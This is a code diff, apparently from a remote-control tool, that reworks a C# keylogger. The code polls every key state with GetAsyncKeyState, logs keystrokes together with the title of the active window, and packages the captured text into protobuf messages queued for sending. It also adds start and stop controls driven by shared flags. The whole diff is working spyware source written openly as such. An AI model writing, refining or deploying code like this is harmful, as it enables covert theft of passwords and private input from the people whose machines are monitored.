@@ -7,7 +7,9 @@ using System.Management;
 using System.Runtime.InteropServices;
 using System.Security.Cryptography.X509Certificates;
 using System.Text;
+using System.Windows.Forms;
 using UsingProtobuf;
+
 namespace SystemControl
 {
     public static class Win32Native
@@ -381,41 +383,53 @@ namespace SystemControl
     { 222, "'" },
     { 226, "\\" }
 };
-        public static void LunchKeyLog(ManualResetEvent Record)
+        public static ProtobufMessage LunchKeyLog(SharedBool sbool)
         {
             Console.WriteLine("Keylogger Started");
-            Record.Set();
+            sbool.Value = true;
+            return new ProtobufMessage { ProtobufType = "null", ProtobufData = null };
         }
-
-        public static void KeyLog(ManualResetEvent Record, List<ProtobufMessage> messages, string condition = "null")
+        public static ProtobufMessage StopKeyLog(SharedBool sbool)
+        {
+            Console.WriteLine("Keylogger Stopped");
+            sbool.Value = false;
+            return new ProtobufMessage { ProtobufType = "null", ProtobufData = null };
+        }
+        public static void KeyLog(SharedBool Record, SharedBool ableToSend, List<ProtobufMessage> messages, string condition = "null")
         {
             string buffer = "";
             string LastWindowName = "";
             string CurrentWindowName = "";
             ProtobufMessage message;
             message.ProtobufType = "KeyLoggerOutput";
-            bool ableToSend = false;
+            //SharedBool ableToSend = new SharedBool();
+            ableToSend.Value = false;
             Thread t = new Thread(() =>
             {
-                while (Record.WaitOne(5))
+                while (true)
                 {
-                    if (ableToSend)
+                    while (Record.Value)
                     {
-                        Console.WriteLine("Sending KeyLog Data");
-                        Console.WriteLine(buffer);
-                        message.ProtobufData = new UsingProtobuf.KeyLoggerOutputt(condition, "KeyLog()", buffer).ToByteArray();
-                        messages.Add(message);
-                        buffer = "";
-                        Record.Reset();
-                        ableToSend = false;
+                        if (ableToSend.Value)
+                        {
+                            Console.WriteLine("Sending KeyLog Data");
+                            Console.WriteLine(buffer);
+                            message.ProtobufData = new UsingProtobuf.KeyLoggerOutputt(condition, "KeyLog()", buffer).ToByteArray();
+                            messages.Add(message);
+                            buffer = "";
+                            ableToSend.Value = false;
+                        }
                     }
                 }
             });
             t.Start();
             while (true)
             {
-                CurrentWindowName = ProgramWindow.GetFocusedWindowTitle();
                 Thread.Sleep(1);
+                if (!Record.Value)
+                    buffer = "";
+                CurrentWindowName = "";
+                CurrentWindowName = ProgramWindow.GetFocusedWindowTitle();
                 for (int i = 0; i < 255; i++)
                 {
                     int keyState = GetAsyncKeyState(i);
@@ -423,17 +437,20 @@ namespace SystemControl
                     {
                         Console.WriteLine(keys[i]);
                         buffer += keys[i];
-                        if (LastWindowName != CurrentWindowName)
-                        {
-                            Console.WriteLine("Hello");
-                            buffer += $"[Switched To a new Window Called {CurrentWindowName}]";
-                            ableToSend = true;
-                        }
                         break;
                     }
                 }
-                LastWindowName = CurrentWindowName;
-                
+                if ((LastWindowName != CurrentWindowName) && (!string.IsNullOrEmpty(CurrentWindowName) && !string.IsNullOrEmpty(LastWindowName)))
+                {
+                    lock (Record)
+                    {
+                        buffer += $"[Switched To a new Window Called {CurrentWindowName}]";
+                        ableToSend.Value = true;
+                        Thread.Sleep(30);
+                    }
+                }
+                LastWindowName = $"{CurrentWindowName}";
+                ableToSend.Value = false;
             }
         }
     }
